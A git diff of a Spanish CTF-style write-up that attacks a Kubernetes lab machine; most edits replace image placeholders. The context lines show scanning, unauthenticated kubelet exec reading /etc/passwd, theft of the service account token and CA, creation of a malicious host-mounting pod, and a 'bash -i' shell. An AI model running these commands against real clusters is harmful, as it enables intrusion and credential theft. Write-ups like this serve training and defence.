@@ -61,7 +61,7 @@ nmap -sCV -p22,2379,2380,8443,10249,10250,10256 -oA scanTcpVersionPorts "$IP_TAR
 > - `-sC`: ejecuta los scripts NSE de la categoría `default`.
 > - `-oA`: guarda la salida en todos los formatos.
 
-**imagen**
+![nmap-version-scan](./assets/imgs/scanTcpVersionPorts.svg)
 
 Como vemos, el campo SAN de los certificados mostrados indica que fueron emitidos por una autoridad de certificación (CA) privada para un clúster de Kubernetes. Esto se debe a que las CA públicas tienen prohibido desde 2015 emitir certificados para nombres internos como `localhost` o `steamcloud`, y para rangos de IP privadas como `10.129.96.167`. La presencia de nombres como `kubernetes.default.svc.cluster.local` en el SAN confirma que se trata de una CA privada, típica de un clúster de Kubernetes.
 
@@ -105,7 +105,9 @@ curl -kis https://10.129.96.167:8443/apis
 curl -kis https://10.129.96.167:8443/api/v1/namespaces
 ```
 
-**imagenes**
+![curl-version-apiserver](./assets/imgs/curl-version-apiserver.svg)
+
+![curl-api-apiserver](./assets/imgs/curl-api-apiserver.svg)
 
 El primer `curl` hacia `/version` responde de forma correcta (`200 OK`), lo que nos confirma que corre el servicio `kube-apiserver`. Los tre últimos muestran un estado `403`, es decir, no tenemos permiso de acceso debido al RBAC (Role-Based Access Control) de Kubernetes.
 
@@ -120,7 +122,7 @@ curl -ks https://10.129.96.167:10250/pods -o pods.json
 
 El primer curl es solo para confirmar que tenemos respuesta valida.
 
-**image**
+![curl-kubelet-pods](./assets/imgs/curl-pods-kubelet.svg)
 
 Listamos los pods con el siguiente comando.
 
@@ -128,9 +130,9 @@ Listamos los pods con el siguiente comando.
 kubeletctl pods -s 10.129.96.167
 ```
 
-**imagen**
+![list-pods](./assets/imgs/pods.list.svg)
 
-Si tienes problemas con configuraciones de `kubeletctl`, puedes usar la flag `--ignoreconfig`.
+> Si tienes problemas con configuraciones de `kubeletctl`, puedes usar la flag `--ignoreconfig`.
 
 Sospechamos que el pod `nginx` podría ejecutar comandos, ya que pertenece al namespace `default`. Razones por las cuales elegimos este pod:
 
@@ -143,7 +145,7 @@ También podríamos automatizar esta elección utilizando el siguiente comando:
 kubeletctl --server 10.129.96.167 scan rce
 ```
 
-**imagen**
+![scan-rce-pods](./assets/imgs/scan-rce-pods.svg)
 
 El `+` nos indica que podemos usar `nginx`. Evitamos la otra opción por las razones dadas arriba.
 
@@ -161,7 +163,7 @@ kubeletctl -s 10.129.96.167 -c nginx -p nginx -n default exec 'cat /etc/passwd'
 > - `-n`: namespace al que pertenece.
 > - `exec <command>`: comando que queremos ejecutar.
 
-**imagen**
+![cat-etc-passwd](./assets/imgs/rce-cat-etc-passwd.svg)
 
 Según HackTricks [^2], la ruta para buscar el token, `ca.crt` y el namespace es `/var/run/secrets/kubernetes.io/serviceaccount`, pero solo si el automount está habilitado. También podríamos buscar esta ruta filtrando el archivo `pods.json` que obtuvimos anteriormente. Listamos esta ruta para verificar.
 
@@ -169,7 +171,7 @@ Según HackTricks [^2], la ruta para buscar el token, `ca.crt` y el namespace es
 kubeletctl -s 10.129.96.167 -c nginx -p nginx -n default exec 'ls -l /var/run/secrets/kubernetes.io/serviceaccount'
 ```
 
-**imagen**
+![list-secrets](./assets/imgs/ls.secrets.svg)
 
 Copiamos los archivos `ca.crt` y `token`, y verificamos qué permisos tenemos utilizando la herramienta `kubectl`.
 
@@ -177,6 +179,8 @@ Copiamos los archivos `ca.crt` y `token`, y verificamos qué permisos tenemos ut
 kubeletctl -s 10.129.96.167 -c nginx -p nginx -n default exec 'cat /var/run/secrets/kubernetes.io/serviceaccount/token' > token
 kubeletctl -s 10.129.96.167 -c nginx -p nginx -n default exec 'cat /var/run/secrets/kubernetes.io/serviceaccount/ca.crt' > ca.crt
 ```
+
+> Para este punto ya podriamos obtener una shell mediante exec 'bash -i' y asi leer la primera flag 'user.txt'.
 
 Para utilizar la herramienta `kubectl` podremos hacerlo de dos formas:
 
@@ -207,7 +211,7 @@ kubectl get pods
 kubectl -s https://10.129.96.167:8443 --token "$TOKEN" --certificate-authority=ca.crt get pods
 ```
 
-**image**
+![pods-200ok](./assets/imgs/get.pods.kubectl.svg)
 
 Listamos las acciones que tenemos permitidas en el namespace en el que estamos.
 
@@ -215,7 +219,7 @@ Listamos las acciones que tenemos permitidas en el namespace en el que estamos.
 kubectl -s https://10.129.96.167:8443 --token "$TOKEN" --certificate-authority=ca.crt auth can-i --list
 ```
 
-**image**
+![list-perm](./assets/imgs/list.auth.namespace.svg)
 
 Vemos que podemos crear un pod, es decir, podemos montar un contenedor utilizando la raíz del host de nuestro target. Entonces, creamos un pod malicioso.
 
@@ -246,7 +250,7 @@ kubectl -s https://10.129.96.167:8443 --token "$TOKEN" --certificate-authority=c
 
 Obtenemos la siguiente respuesta.
 
-**image**
+![create-evil](./assets/imgs/create-evil-pod.svg)
 
 Verificamos si el pod se creó.
 
@@ -254,19 +258,17 @@ Verificamos si el pod se creó.
 kubeletctl pods -s 10.129.96.167
 ```
 
-**image**
+![verify-pod-created](./assets/imgs/verify-pod-created.svg)
 
 Efectivamente, el pod fue creado.
 
 ## Escalada de privilegios / Post-explotación
 
-Ejecutamos una shell en el pod. Si `bash -i` no proporciona una TTY, podemos usar `kubectl exec -it`:
+Ejecutamos una shell en el pod
 
 ```bash
 kubeletctl -s 10.129.96.167 -c foxsploit -p foxsploit -n default exec 'bash -i'
 ```
-
-**imagen**
 
 Dentro del pod, la raíz del host está montada en `/mnt`. Para obtener acceso como root en el host, podemos añadir nuestra clave pública SSH al usuario root:
 
